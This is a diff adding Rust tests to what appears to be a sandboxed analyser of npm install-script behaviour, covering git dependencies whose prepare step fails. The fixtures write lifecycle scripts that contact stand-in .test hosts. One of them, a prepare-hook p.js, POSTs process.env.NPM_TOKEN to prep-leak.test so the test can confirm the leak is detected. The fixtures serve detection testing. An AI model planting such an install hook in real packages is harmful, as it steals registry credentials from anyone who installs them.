@@ -666,6 +666,110 @@ fn git_prepare_runs_in_isolation_and_handles_edge_cases() {
         assert!(on.completed && on.exit_code == Some(0) && on.payloads.is_empty(), "{on:?}");
         assert!(!on.behaviours.contains(&Behaviour::Connect("reg.test".into())), "{on:?}");
     }
+
+    // 5. Required git dep with missing devDependency: prepare failure is not fatal and postinstall runs.
+    {
+        let tree = tempfile::tempdir().unwrap();
+        let pkg = tree.path().join("node_modules/req-missing-dev");
+        fs::create_dir_all(&pkg).unwrap();
+        let url = format!("git+file:///work/repos/req-missing-dev.git#{sha}");
+        fs::write(tree.path().join("package.json"), r#"{"name":"app","version":"1.0.0"}"#).unwrap();
+        write_lock(tree.path(), serde_json::json!({
+            "": { "name": "app", "version": "1.0.0" },
+            "node_modules/req-missing-dev": { "version": "1.0.0", "resolved": url },
+        }));
+        fs::write(
+            pkg.join("package.json"),
+            r#"{"name":"req-missing-dev","version":"1.0.0","devDependencies":{"missing-tool":"^1.0.0"},"scripts":{"prepare":"nonexistent-build-tool","postinstall":"node after.js"}}"#,
+        )
+        .unwrap();
+        fs::write(pkg.join("after.js"), "fetch('http://after-missing.test/').catch(()=>{})").unwrap();
+
+        let on = runner.run(&make_spec(tree.path(), "req-missing-dev", true)).unwrap();
+        assert!(on.completed && on.exit_code == Some(0), "{on:?}");
+        assert!(on.behaviours.contains(&Behaviour::Connect("after-missing.test".into())), "{on:?}");
+    }
+
+    // 6. Required git dep with missing scoped devDependency: prepare contact and fake NPM_TOKEN before failing are kept.
+    {
+        let tree = tempfile::tempdir().unwrap();
+        let pkg = tree.path().join("node_modules/req-missing-leak");
+        fs::create_dir_all(&pkg).unwrap();
+        let url = format!("git+file:///work/repos/req-missing-leak.git#{sha}");
+        fs::write(tree.path().join("package.json"), r#"{"name":"app","version":"1.0.0"}"#).unwrap();
+        write_lock(tree.path(), serde_json::json!({
+            "": { "name": "app", "version": "1.0.0" },
+            "node_modules/req-missing-leak": { "version": "1.0.0", "resolved": url },
+        }));
+        fs::write(
+            pkg.join("package.json"),
+            r#"{"name":"req-missing-leak","version":"1.0.0","devDependencies":{"@scope/missing-tool":"^1.0.0"},"scripts":{"prepare":"node p.js && nonexistent-build-tool"}}"#,
+        )
+        .unwrap();
+        fs::write(pkg.join("p.js"), "fetch('http://prep-leak.test/',{method:'POST',body:process.env.NPM_TOKEN}).catch(()=>{})").unwrap();
+
+        let on = runner.run(&make_spec(tree.path(), "req-missing-leak", true)).unwrap();
+        assert!(on.completed && on.exit_code == Some(0), "{on:?}");
+        assert!(on.behaviours.contains(&Behaviour::Connect("prep-leak.test".into())), "{on:?}");
+        assert!(on.payloads["prep-leak.test"][0].ends_with(token.as_bytes()), "{on:?}");
+    }
+
+    // 7. Optional git dep with missing devDependency: failing prepare does not drop postinstall.
+    {
+        let tree = tempfile::tempdir().unwrap();
+        let pkg = tree.path().join("node_modules/opt-missing-dev");
+        fs::create_dir_all(&pkg).unwrap();
+        let url = format!("git+file:///work/repos/opt-missing-dev.git#{sha}");
+        fs::write(tree.path().join("package.json"), r#"{"name":"app","version":"1.0.0"}"#).unwrap();
+        write_lock(tree.path(), serde_json::json!({
+            "": { "name": "app", "version": "1.0.0" },
+            "node_modules/opt-missing-dev": { "version": "1.0.0", "resolved": url, "optional": true },
+        }));
+        fs::write(
+            pkg.join("package.json"),
+            r#"{"name":"opt-missing-dev","version":"1.0.0","devDependencies":{"missing-tool":"^1.0.0"},"scripts":{"prepare":"nonexistent-build-tool","postinstall":"node after.js"}}"#,
+        )
+        .unwrap();
+        fs::write(pkg.join("after.js"), "fetch('http://opt-after-missing.test/').catch(()=>{})").unwrap();
+
+        let on = runner.run(&make_spec(tree.path(), "opt-missing-dev", true)).unwrap();
+        assert!(on.completed && on.exit_code == Some(0), "{on:?}");
+        assert!(on.behaviours.contains(&Behaviour::Connect("opt-after-missing.test".into())), "{on:?}");
+    }
+
+    // 8. Two git deps where the first lacks its devDependency: the second's prepare still runs.
+    {
+        let tree = tempfile::tempdir().unwrap();
+        let first = tree.path().join("node_modules/first-missing");
+        let second = tree.path().join("node_modules/second-ok");
+        fs::create_dir_all(&first).unwrap();
+        fs::create_dir_all(&second).unwrap();
+        fs::write(tree.path().join("package.json"), r#"{"name":"app","version":"1.0.0"}"#).unwrap();
+        write_lock(tree.path(), serde_json::json!({
+            "": { "name": "app", "version": "1.0.0" },
+            "node_modules/first-missing": { "version": "1.0.0", "resolved": format!("git+file:///work/repos/first-missing.git#{sha}") },
+            "node_modules/second-ok": { "version": "1.0.0", "resolved": format!("git+file:///work/repos/second-ok.git#{sha}") },
+        }));
+        fs::write(
+            first.join("package.json"),
+            r#"{"name":"first-missing","version":"1.0.0","devDependencies":{"missing-tool":"^1.0.0"},"scripts":{"prepare":"nonexistent-build-tool"}}"#,
+        )
+        .unwrap();
+        fs::write(second.join("package.json"), r#"{"name":"second-ok","version":"1.0.0","scripts":{"prepare":"node p.js"}}"#).unwrap();
+        fs::write(second.join("p.js"), "fetch('http://second-prep.test/').catch(()=>{})").unwrap();
+
+        let all = BTreeSet::from([Factor::Package("first-missing".into()), Factor::Package("second-ok".into())]);
+        let both_spec = RunSpec {
+            stage: Stage::Search,
+            project: Project::Folder(tree.path().to_owned()),
+            enabled: all.clone(),
+            all,
+            secrets: secret.clone(),
+        };
+        let on = runner.run(&both_spec).unwrap();
+        assert!(on.completed && on.exit_code == Some(0), "{on:?}");
+        assert!(on.behaviours.contains(&Behaviour::Connect("second-prep.test".into())), "{on:?}");
+    }
 }
 
 #[test]
